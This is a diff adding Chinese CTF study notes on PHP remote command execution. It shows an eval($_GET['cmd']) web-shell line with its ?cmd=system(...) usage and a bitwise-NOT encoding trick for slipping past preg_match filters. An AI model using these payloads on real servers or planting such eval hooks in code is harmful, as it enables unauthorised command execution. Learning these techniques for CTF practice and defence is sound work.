@@ -1,5 +1,38 @@
 ### 知识篇
 
+#### PHP
+
+##### 如何执行系统命令
+
+在RCE和文件上传等类型的题目中，往往会遇到`eval()`函数执行命令的攻击点，如以下例子：
+
+```php
+eval(system("ls /"));	/ 直接执行system函数，打印输出，eval不会执行任何内容，可以删去
+eval('system("ls /");'); / system函数被放在字符串里，eval函数执行字符串（里面的PHP代码），所以需要添加;
+```
+
+第二种往往通过参数传递的方法执行：
+
+```php
+eval($_GET["cmd"]);	/ 利用方法为在url后加?cmd=system("xxx命令");
+```
+
+##### pre_match绕过技术
+
+使用取反可以绕过字符匹配并执行命令：
+
+```php
+<?php
+echo urlencode(~'system');
+echo "\n";
+echo urlencode(~'ls /');
+echo "\n";
+echo urlencode(~';');
+?>
+```
+
+但是在我本地PHP8的环境下这个方法可以绕过匹配但已经不能被`eval()`执行了。
+
 ### 工具篇
 
 ### 教程篇
